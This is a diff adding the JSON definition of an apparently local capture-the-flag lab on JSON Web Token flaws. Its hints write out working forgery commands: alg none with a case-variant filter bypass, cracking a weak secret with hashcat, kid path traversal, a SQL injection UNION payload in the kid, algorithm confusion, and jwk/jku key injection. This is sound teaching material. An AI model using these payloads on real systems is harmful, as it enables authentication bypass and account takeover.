@@ -1,0 +1,191 @@
+{
+  "id": "jwt",
+  "order": 90,
+  "title": "JSON Web Tokens",
+  "flag_prefix": "jwt",
+  "app": "Gatefold",
+  "app_kind": "a record club with ten rooms",
+  "summary": "Ten rooms, each handing out a signed pass and each checking it in its own way: not at all, alg none, a weak secret, a key id that is a file or a query, RSA checked as HMAC, a key that travels inside the pass or behind a URL. And one room that does everything right.",
+  "stack": [
+    "PHP 8.3",
+    "Apache",
+    "OpenSSL",
+    "SQLite"
+  ],
+  "compose": "jwt",
+  "services": [
+    {
+      "name": "Gatefold",
+      "url": "http://127.0.0.1:8190"
+    },
+    {
+      "name": "Exploit server",
+      "url": "http://localhost:8191"
+    }
+  ],
+  "brief": [
+    "Gatefold is a record club that grew one room at a time. Join, walk into a room and ask for a pass: you get a JSON Web Token that says who you are and that your role is member.",
+    "Every room has a staff door that opens for a pass whose role is staff. Nobody will sign that pass for you, so make it yourself. The rooms are in the order they were built, and each was written by somebody who had learned one more thing about tokens."
+  ],
+  "rules": [
+    "In scope: everything on 127.0.0.1:8190. The exploit server on localhost:8191 is your own machine: it hosts files and logs requests.",
+    "Flags look like FLAG{jwt_xxxxxxxx} and are dealt again for every new container.",
+    "A staff door is knocked on with a pass: curl -H \"Authorization: Bearer $PASS\" http://127.0.0.1:8190/api/ROOM/staff. Each room page has a box that does the same.",
+    "The door tells you why it stays shut. Send it broken passes on purpose and read the answers.",
+    "labs/jwt/forge.py builds tokens with the standard library (and openssl for RSA). jwt_tool, Burp's JWT Editor or jwt.io do the same job.",
+    "Signing keys are made again on every start, so a pass does not survive `docker compose restart jwt`. Flags and progress do."
+  ],
+  "reference": "reference/index.html",
+  "challenges": [
+    {
+      "id": "listening",
+      "tier": "easy",
+      "points": 100,
+      "title": "Listening room",
+      "where": "/room/listening",
+      "objective": "The listening room only ever needed to know your name. Change your pass so that it says staff, and open the staff door.",
+      "hints": [
+        "A pass has three parts separated by dots. The first two are base64url JSON: decode them (the room page does it for you).",
+        "Change role to staff in the second part, encode it again and put the token back together with the old signature.",
+        "This room reads the pass and never checks the signature, so any third part will do: python3 labs/jwt/forge.py hs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --key anything"
+      ],
+      "technique": "The signature is never verified (decode instead of verify)",
+      "ref": "#the-signature-is-not-checked"
+    },
+    {
+      "id": "swap",
+      "tier": "easy",
+      "points": 100,
+      "title": "Swap shelf",
+      "where": "/room/swap",
+      "objective": "The swap shelf does check signatures: a pass with a changed role is refused. Its token library also supports a kind of pass that has no signature to check.",
+      "hints": [
+        "The header of a pass says how it was signed: \"alg\":\"HS256\". The standard defines one more value for tokens that are not signed at all.",
+        "Set alg to none in the header and send the token with an empty third part. Keep the last dot.",
+        "python3 labs/jwt/forge.py none '{\"sub\":\"me\",\"role\":\"staff\"}'"
+      ],
+      "technique": "alg: none",
+      "ref": "#alg-none"
+    },
+    {
+      "id": "mailing",
+      "tier": "medium",
+      "points": 200,
+      "title": "Mailing list",
+      "where": "/room/mailing",
+      "objective": "The mailing list runs on the same library as the swap shelf, with one line added in front to refuse unsigned passes. Get past that line.",
+      "hints": [
+        "Send the pass from the swap shelf here and read the refusal. It is not the library speaking: it is the line somebody added.",
+        "The added line compares the alg with one exact word. The library behind it is more relaxed about how that word is written.",
+        "Capitals: python3 labs/jwt/forge.py none '{\"sub\":\"me\",\"role\":\"staff\"}' --alg-name NoNe"
+      ],
+      "technique": "alg: none past a case-sensitive filter (None, NONE, nOnE)",
+      "ref": "#alg-none"
+    },
+    {
+      "id": "shop",
+      "tier": "medium",
+      "points": 200,
+      "title": "Shop",
+      "where": "/room/shop",
+      "objective": "The shop signs with HS256 and checks properly. The secret it signs with was the first password that came to mind. Find it and sign your own pass.",
+      "hints": [
+        "An HS256 signature is an HMAC of the first two parts with a secret. You hold a valid pass, so you can test guesses on your own machine without sending anything.",
+        "hashcat -a 0 -m 16500 pass.txt rockyou.txt, or john pass.txt --wordlist=rockyou.txt --format=HMAC-SHA256, or jwt_tool PASS -C -d rockyou.txt. The secret is near the top of the list.",
+        "With the secret: python3 labs/jwt/forge.py hs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --key THE_SECRET"
+      ],
+      "technique": "Cracking a weak HS256 secret offline, then signing",
+      "ref": "#a-weak-secret"
+    },
+    {
+      "id": "archive",
+      "tier": "medium",
+      "points": 200,
+      "title": "Archive",
+      "where": "/room/archive",
+      "objective": "The archive rotates its keys, so every pass names the key file that signed it. Sign a pass with a key file whose contents you already know.",
+      "hints": [
+        "Look at the header of your pass: \"kid\":\"2024-a.key\". The archive opens a file with that name and uses what is in it as the HMAC secret.",
+        "The name is yours to write. Which file on any Linux machine do you know the contents of? There is one that is always empty.",
+        "Point the kid at /dev/null and sign with an empty secret: python3 labs/jwt/forge.py hs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --key '' --header '{\"kid\":\"../../../../../../dev/null\"}'"
+      ],
+      "technique": "kid path traversal to a file with known contents (/dev/null: empty key)",
+      "ref": "#the-kid"
+    },
+    {
+      "id": "pressing",
+      "tier": "hard",
+      "points": 300,
+      "title": "Pressing plant",
+      "where": "/room/pressing",
+      "objective": "The pressing plant keeps its signing keys in a database table and looks them up by the kid in the pass. Make the lookup return a secret of your choosing.",
+      "hints": [
+        "Put a single quote in the kid and knock. The door tells you more than it should about how the key is found.",
+        "The kid goes into a query like SELECT secret FROM signing_keys WHERE kid = '...'. You do not need to read anything from the database: you need the query to return a value you already know.",
+        "A UNION does it: python3 labs/jwt/forge.py hs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --key zqx --header \"{\\\"kid\\\":\\\"x' UNION SELECT 'zqx'-- -\\\"}\""
+      ],
+      "technique": "SQL injection in the kid: the query returns the attacker's key",
+      "ref": "#the-kid"
+    },
+    {
+      "id": "boxoffice",
+      "tier": "hard",
+      "points": 300,
+      "title": "Box office",
+      "where": "/room/boxoffice",
+      "objective": "The box office signs with RSA and publishes its public key so that anyone can check a ticket. You cannot sign with a public key. Unless the door can be talked into using it for something else.",
+      "hints": [
+        "The door checks a pass with one key, the public key, and takes the algorithm from the header of the pass. What does it do with that key when the header says HS256?",
+        "It uses the public key as the HMAC secret. You have that secret: download /room/boxoffice/public.pem and do not change a byte of it, the final newline included.",
+        "curl -s http://127.0.0.1:8190/room/boxoffice/public.pem -o box.pem; python3 labs/jwt/forge.py hs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --keyfile box.pem"
+      ],
+      "technique": "Algorithm confusion: RS256 to HS256 with the public key as the secret",
+      "ref": "#rs256-checked-as-hs256"
+    },
+    {
+      "id": "radio",
+      "tier": "hard",
+      "points": 300,
+      "title": "Radio",
+      "where": "/room/radio",
+      "objective": "Radio passes carry, in their own header, the public key that checks them, so the listening app works offline. Sign a pass with a key of your own.",
+      "hints": [
+        "Decode the header of your pass. Next to alg there is a jwk: an RSA public key written as JSON, with the numbers n and e.",
+        "The door checks the signature with whatever key the pass brings. Make a key pair, sign with your private key and put your public key where theirs was.",
+        "openssl genrsa -out mine.pem 2048; python3 labs/jwt/forge.py rs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --pem mine.pem --jwk"
+      ],
+      "technique": "jwk header injection: the token brings its own key",
+      "ref": "#your-own-key"
+    },
+    {
+      "id": "tourbus",
+      "tier": "hard",
+      "points": 300,
+      "title": "Tour bus",
+      "where": "/room/tourbus",
+      "objective": "Tour bus passes say, in a jku field, where to download the set of keys that checks them. Make the bus download yours.",
+      "hints": [
+        "Your pass has \"jku\":\"http://127.0.0.1:8190/room/tourbus/jwks.json\" and a kid. Open that address: it is a list of public keys, each with a kid.",
+        "The bus fetches whatever address the pass names. Publish a key set of your own on the exploit server, under /jwks.json with Content-Type: application/json.",
+        "python3 labs/jwt/forge.py jwks --pem mine.pem --kid mine prints the key set to store there. Then: python3 labs/jwt/forge.py rs256 '{\"sub\":\"me\",\"role\":\"staff\"}' --pem mine.pem --header '{\"kid\":\"mine\",\"jku\":\"http://localhost:8191/jwks.json\"}'"
+      ],
+      "technique": "jku header injection: the key set is downloaded from the attacker",
+      "ref": "#your-own-key"
+    },
+    {
+      "id": "backstage",
+      "tier": "final",
+      "points": 500,
+      "title": "Backstage",
+      "where": "/room/backstage",
+      "objective": "Backstage does it properly: RS256 only, one pinned key, nothing in the header is believed. Every trick from the other rooms fails here. Get in anyway, with a pass that the club signed itself.",
+      "hints": [
+        "If you cannot sign, find something that signs for you. Which other part of the club hands out tokens made with the same key? Compare the kid of your backstage pass with everything else the club gives you.",
+        "The fan club prints badges with the club key, and a badge has a role: the part you play. The form offers three. The server prints whatever word it is sent.",
+        "Ask for a badge with title=staff (curl -b 'gf_session=...' -d 'title=staff' http://127.0.0.1:8190/fanclub/badge -c - , or change the option in the developer tools) and show that badge at the backstage door. Its audience says fanclub. Backstage never reads it."
+      ],
+      "technique": "A token that is valid where it should not be: same key, no audience check",
+      "ref": "#a-token-that-is-valid-somewhere-else"
+    }
+  ]
+}
